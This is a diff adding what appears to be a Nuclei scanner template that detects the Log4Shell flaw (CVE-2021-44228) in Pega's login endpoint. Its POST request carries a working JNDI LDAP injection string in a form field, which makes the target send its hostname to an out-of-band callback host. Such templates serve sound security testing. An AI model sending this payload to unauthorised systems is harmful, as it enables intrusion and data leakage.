@@ -1,0 +1,50 @@
+id: pega-log4j-rce
+info:
+  name: Pega - Remote Code Execution (Apache Log4j)
+  severity: critical
+  tags:
+  - cve
+  - cve2021
+  - rce
+  - jndi
+  - log4j
+  - pega
+  - oast
+  - kev
+  - vuln
+  cve: CVE-2021-44228
+requests:
+- raw:
+  - 'GET /prweb/ HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+    '
+  - 'POST {{location}} HTTP/1.1
+
+    Host: {{Hostname}}
+
+    Origin: {{RootURL}}
+
+    Referer: {{location}}
+
+    Content-Type: application/x-www-form-urlencoded
+
+
+    pzAuth=guest&UserIdentifier=${jndi:ldap://${:-{{rand1}}}${:-{{rand2}}}.${hostName}.username.{{interactsh-url}}/{{str}}}&Password=a&pyActivity%3DCode-Security.Login=&lockScreenID=&lockScreenPassword=&newPassword=&confirmNewPassword=
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: all
+    condition: or
+    words:
+    - dns
+  - type: regex
+    part: all
+    condition: or
+    regex:
+    - \d{6}\.([a-zA-Z0-9\.\-]+)\.([a-z0-9]+)\.([a-z0-9]+)\.([a-z0-9]+)\.\w+
